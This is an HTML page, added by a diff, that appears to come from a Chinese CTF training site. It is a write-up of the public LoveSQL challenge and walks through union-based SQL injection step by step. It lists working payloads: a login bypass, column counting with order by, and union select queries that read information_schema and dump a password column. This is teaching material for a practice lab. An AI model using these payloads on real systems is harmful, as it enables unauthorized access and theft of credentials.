@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="robots" content="noindex">
+  <title>LoveSQL：union 注入标准流程（公开经典题） · 题解区</title>
+  <meta name="description" content="[极客大挑战 2019] LoveSQL 复盘：union 联合查询注入四步流程。">
+  <meta name="theme-color" content="#05070d">
+  <link rel="icon" href="../favicon.svg" type="image/svg+xml">
+  <link rel="stylesheet" href="../styles.css">
+</head>
+<body class="sub">
+  <header class="nav">
+    <div class="wrap nav-inner">
+      <a class="brand" href="../">
+        <span class="brand-mark" aria-hidden="true"><i></i><i></i><i></i></span>
+        <span class="brand-text">
+          <small>CTF LAB</small>
+          <strong>实训导航</strong>
+        </span>
+      </a>
+      <nav class="nav-links">
+        <a href="./">返回题目列表</a>
+        <a href="../">返回主站</a>
+      </nav>
+    </div>
+  </header>
+
+  <main>
+    <article class="doc">
+      <p class="card-tag tag-magenta">SQL 注入 · 公开经典题</p>
+      <h1>[极客大挑战 2019] LoveSQL</h1>
+      <p class="doc-meta">考点：SQL 注入（union 联合查询） · 对应第 9 讲 注入 · 平台：BUUCTF / CTF²</p>
+
+      <h2>题目背景</h2>
+      <p>还是登录框。EasySQL 的下一步：万能密码登进去之后 Flag 并不直接给，需要用 union 注入把数据一行一行查出来——这是 union 注入的标准四步流程。</p>
+
+      <h2>考点分析</h2>
+      <p>union 联合查询注入：确认列数 → 找回显位 → 查库名表名 → 查字段内容。字符型注入点，闭合方式与 EasySQL 相同。对应第 9 讲「注入」。</p>
+
+      <h2>复现步骤</h2>
+      <ol>
+        <li><code>admin' or 1=1#</code> 登录成功，但页面没有 Flag，提示继续注入。</li>
+        <li><code>1' order by 3#</code> 正常、<code>order by 4#</code> 报错——查询共 3 列。</li>
+        <li><code>1' union select 1,2,3#</code>——页面回显了 2、3 两个位置，就是回显位。</li>
+        <li><code>1' union select 1,database(),3#</code>——得到当前库名（geek）。</li>
+        <li><code>1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database()#</code>——得到表名（含 l0ve_lyth）。</li>
+        <li><code>1' union select 1,2,group_concat(password) from l0ve_lyth#</code>——密码列里就是 Flag。表名、字段名以实际查询结果为准。</li>
+      </ol>
+      <details>
+        <summary>Flag（点开显示）</summary>
+        <p>在最后一步的回显里，形如 <code>flag{...}</code>。不同环境值不同，以实际环境为准。</p>
+      </details>
+
+      <h2>复盘与追问</h2>
+      <p>课堂会追问：<code>order by</code> 为什么能测列数（按列号排序，超出列数就报错）？回显位是什么意思？<code>information_schema</code> 这张系统库表里存的是什么？四步流程能背下来，换个注入点也照走一遍。</p>
+      <p class="doc-back"><a href="./">← 返回题目列表</a></p>
+    </article>
+  </main>
+
+  <footer class="footer">
+    <div class="wrap footer-inner">
+      <div>
+        <strong>题解区</strong>
+        <p>收录公开经典题的教学整理。教程以 Hello-CTF 为准，题目以 CTF² 为准。</p>
+      </div>
+      <ul>
+        <li><a href="../">返回主站</a></li>
+        <li><a class="ext" href="https://hello-ctf.com/" target="_blank" rel="noopener noreferrer">Hello-CTF</a></li>
+        <li><a class="ext" href="https://ctf2.dasctf.com/" target="_blank" rel="noopener noreferrer">CTF²</a></li>
+      </ul>
+    </div>
+  </footer>
+</body>
+</html>
